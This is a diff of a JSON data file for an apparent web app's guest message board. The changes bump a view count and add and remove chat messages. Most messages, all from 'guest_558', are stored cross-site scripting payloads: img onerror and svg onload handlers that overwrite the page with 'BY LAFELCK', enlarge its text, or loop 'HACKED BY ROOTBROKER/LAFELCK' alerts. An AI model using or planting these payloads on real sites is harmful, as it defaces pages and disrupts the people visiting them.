@@ -1,7 +1,12 @@
 {
-  "views": 1432,
+  "views": 1433,
   "likes": 58,
   "messages": [
+    {
+      "user": "guest_558",
+      "text": "<img src=x onerror=\"document.body.innerText='BY LAFELCK'\">",
+      "time": 1797729291221
+    },
     {
       "user": "guest_558",
       "text": "<img src=x onerror=\"s=document.body.style;s.fontSize='15vw'\">",
@@ -21,11 +26,6 @@
       "user": "guest_558",
       "text": "<img src=x onerror='setInterval(\"alert(`HACKED BY ROOTBROKER/LAFELCK`)\",1000)'>",
       "time": 1797728990487
-    },
-    {
-      "user": "guest_558",
-      "text": "<svg onload=setInterval(\"alert('HACKED BY ROOTBROKER / LAFELCK')\",1000)>",
-      "time": 1797728900781
     }
   ],
   "lastGame": {
